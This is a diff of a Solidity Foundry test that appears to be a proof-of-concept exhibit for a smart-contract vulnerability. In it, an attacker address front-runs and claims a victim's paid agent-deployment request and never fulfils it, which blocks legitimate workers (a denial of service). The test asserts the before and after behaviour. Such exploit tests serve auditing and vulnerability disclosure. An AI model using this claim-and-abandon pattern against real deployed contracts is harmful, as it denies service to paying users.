@@ -1,85 +1,66 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_108_L09_r1 is ExhibitHarness {
-    function _configurePayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-    }
+    address internal constant VICTIM = address(0xBEEF);
+    address internal constant LEGIT_WORKER = address(0x1234);
+    address internal constant ATTACKER = address(0xBAD);
 
-    function _createAgentRequest(address user, bytes32 pid) private returns (bytes32 req) {
-        mockToken.mint(user, 1000e18);
-        vm.startPrank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
-        req = blueprint.createAgentWithToken(
-            pid,
-            "base64Proposal",
-            address(0),
-            "https://server.example",
-            address(mockToken)
+    function _createRequest(bytes32 pid) internal returns (bytes32 reqID) {
+        vm.prank(VICTIM);
+        reqID = blueprint.createAgentWithToken(
+            pid, "base64Proposal", address(0), "serverURL", address(mockToken)
         );
-        vm.stopPrank();
-    }
-
-    function _isRegisteredWorker(address w) private view returns (bool) {
-        address[] memory ws = blueprint.getWorkerAddresses();
-        for (uint256 i = 0; i < ws.length; i++) {
-            if (ws[i] == w) return true;
-        }
-        return false;
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        _configurePayment();
+        // Setup payment token and cost
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        address user1 = address(0xB0B1);
-        address user2 = address(0xB0B2);
-        address legitWorker = address(0xC0FFEE);
-        address attacker = address(0xBAD);
+        // Victim funds and approves protocol
+        mockToken.mint(VICTIM, 1000e18);
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        bytes32 p1 = keccak256("project-1");
-        bytes32 p2 = keccak256("project-2");
+        // Two fresh unclaimed deployment requests
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 pid2 = bytes32(uint256(2));
+        bytes32 req1 = _createRequest(pid1);
+        bytes32 req2 = _createRequest(pid2);
 
-        bytes32 req1 = _createAgentRequest(user1, p1);
+        _attacker(ATTACKER);
 
-        // Attacker registers as a worker; registry has no revocation path.
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(hex"aabbcc");
-        assertTrue(_isRegisteredWorker(attacker), "attacker not registered as worker");
-
-        // Before attack: legitimate worker can claim a fresh request.
-        vm.startPrank(legitWorker);
+        // BEFORE: legitimate worker claims request 1 successfully
+        vm.prank(LEGIT_WORKER);
         bool okBefore = _probe(
-            "worker_claim",
+            "claimDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, req1)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
         );
-        vm.stopPrank();
         assertTrue(okBefore, "legitimate claim before attack failed");
 
-        // Fresh paid request for user2.
-        bytes32 req2 = _createAgentRequest(user2, p2);
+        // ATTACK: malicious worker claims request 2 and never fulfills it
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        // Attacker claims the fresh request first.
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(p2, req2);
-
-        // After attack: legitimate worker cannot claim the same fresh request.
-        vm.startPrank(legitWorker);
+        // AFTER: legitimate worker cannot claim the fresh request 2
+        vm.prank(LEGIT_WORKER);
         bool okAfter = _probe(
-            "worker_claim",
+            "claimDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, req2)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
         );
-        vm.stopPrank();
-        assertFalse(okAfter, "legitimate claim after attack should revert");
+        assertFalse(okAfter, "legitimate claim after attack should revert (DoS)");
 
-        // No revocation mechanism exists: attacker remains registered indefinitely.
-        assertTrue(_isRegisteredWorker(attacker), "attacker was removed from worker registry");
+        // Third party cannot submit proof for attacker-claimed request
+        vm.prank(VICTIM);
+        vm.expectRevert("Wrong worker address");
+        blueprint.submitProofOfDeployment(pid2, req2, "proof");
     }
 }
